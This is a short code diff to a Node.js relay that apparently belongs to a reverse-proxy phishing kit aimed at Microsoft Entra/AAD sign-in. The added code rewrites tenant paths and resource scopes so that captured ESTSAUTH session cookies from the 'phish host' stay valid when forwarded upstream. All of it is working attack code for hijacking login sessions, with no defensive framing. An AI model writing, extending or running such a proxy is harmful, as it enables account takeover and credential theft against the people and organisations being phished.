@@ -35,6 +35,7 @@
 
 const https = require('https');
 const { URL } = require('url');
+const { rewriteAadScope } = require('./rewrite');
 
 const HEADER_LIMIT = 131072;
 
@@ -75,13 +76,20 @@ function discoveryPayload(host) {
 // hostname, and the shim keeps MSAL's discovery off this path.
 function relayAad(req, res) {
   const upstreamHost = String(req.headers.host || 'login.microsoftonline.com').split(':')[0];
+  // Same `consumers` -> `common` tenant swap and MSA->AAD scope swap the proxy
+  // applies on the phish host (see server.js): `consumers` is MSA-only and
+  // bounces to login.live.com, which ignores a captured AAD `ESTSAUTH`, and the
+  // MSA resource scope is unsupported on a work tenant (AADSTS500015).
+  let upstreamPath = req.url || '';
+  if (/^\/consumers\//.test(upstreamPath)) upstreamPath = `/common/${upstreamPath.slice('/consumers/'.length)}`;
+  upstreamPath = rewriteAadScope(upstreamPath);
   const headers = { ...req.headers, host: upstreamHost };
   delete headers.connection;
   const up = https.request({
     host: upstreamHost,
     port: 443,
     method: req.method,
-    path: req.url,
+    path: upstreamPath,
     servername: upstreamHost,
     headers,
     maxHeaderSize: HEADER_LIMIT,
